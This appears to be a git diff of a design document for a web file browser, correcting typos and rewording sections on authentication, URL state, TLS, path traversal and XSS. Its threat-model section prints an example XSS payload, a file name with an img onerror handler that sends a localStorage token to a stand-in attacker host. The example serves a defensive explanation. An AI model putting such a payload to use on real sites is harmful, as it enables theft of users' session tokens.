@@ -12,7 +12,7 @@ This document serves as a design doc
 - Users should be able to filter the contents by file name (substring match). This is done by the client side
 - Users should be able to sort the contents based on file name, type, size
 - Users should have the clickable breadcrumbs
-- The application should be stateful. The state should be encoded in the URL and not less upon refresh
+- The application should be stateful. The state should be encoded in the URL and not lost upon refresh
 - The application should display errors and loadings appropriately
 
 ###  Non functional requirements
@@ -61,7 +61,7 @@ The user clicks on the `Sign Out` button, the application opens the sign in page
 
 ![loggedOut.drawio.jpg](loggedOut.drawio.jpg)
 
-In addition, the user can also directly navigate using URL without authentication. In such case, the user will be prompted to log in
+In addition, the user can also directly navigate using URL without having to authenticate first. In such case, the user will be prompted to log in
 After logging in, the user will land at the directory path together with the state that they request originally.
 
 ### URL Navigation and Statefulness
@@ -95,7 +95,7 @@ https://localhost:3000/files/web/src/test?filter=file&sort=name&order=desc
 ```
 
 ## Special character and URL Encoding
-One potential proble that we need to handle is the use of special characters (e.g, "?", "&", "="), which can appear in path or filter.
+One potential problem that we need to handle is the use of special characters (e.g, "?", "&", "="), which can appear in path or filter.
 These character, when being written into the URL can break it. 
 Therefore, we need to encode them before writing into the URL, and vice versa, decode them when reading from there.
 The tool we can use are encodeURIComponent for path and URLSearchParams for query params.
@@ -142,9 +142,9 @@ invalid credentials: 401 Unauthorized
 
 ---
 #### **Path: /api/logout**
-http methid: POST
+http method: POST
 bearer: contains token
-This API will delete the token in memory and affectively end the session for this user.
+This API will delete the token in memory and effectively end the session for this user.
 All subsequents api calls will require creating new session, which means the user will have to log in again.
 
 200: OK
@@ -161,7 +161,7 @@ After the `access token` is validated, the array of files and directories for th
 
 Format:
 ```text
-https://localhost:8080/api/files<directory-path>
+https://localhost:8080/api/files/<directory-path>
 
 ```
 
@@ -210,7 +210,7 @@ http.ListenAndServeTLS(":443", "server.crt", "server.key", mux)
 ```
  For quick comparison between 1.2 and 1.3, the latter has lower latency, more modern cipher, more encryption for handshake.
  If a client supports TLS 1.3, Go will automatically use it instead of TLS 1.2.
- With this, if a request comes in unsecured (i.e, http instead of https), it will fail.
+ HTTP is not served; clients must use HTTPS explicitly.
 - **Directory Scope Control (Preventing Path Traversal) **:
 To prevent the user to request for a path in the file system that is off the project directory. These measurement will be implemented:
   - Defining the baseDir (the root dir of the project)
@@ -243,7 +243,7 @@ The password itself will be hashed and saved into memory.
   If we have a malicious file name `<img src=x onerror="fetch('https://bad-faith-actors.xxx?token='+localStorage.getItem('token'))">.txt`
   Browser returns it as `{ "name": "<img src=...>" }`
   - Frontend renders, and browser executes it. The token ends up getting stolen.
-  **However**, in our application, we do not enable the users to create/modify files. This attack vector is neutralized. localstorage is safe here.
+  **However**, in our application, we do not enable the users to create/modify files. This attack vector is mitigated and the risk is reduced in this scoped project,.
   In addition, regarding XSS from URL or filter input, React escapes special characters like < and > before loading them into the page.
   Hence, the browser sees it as text to display, not code to run. This threat therefore is low risk.
 
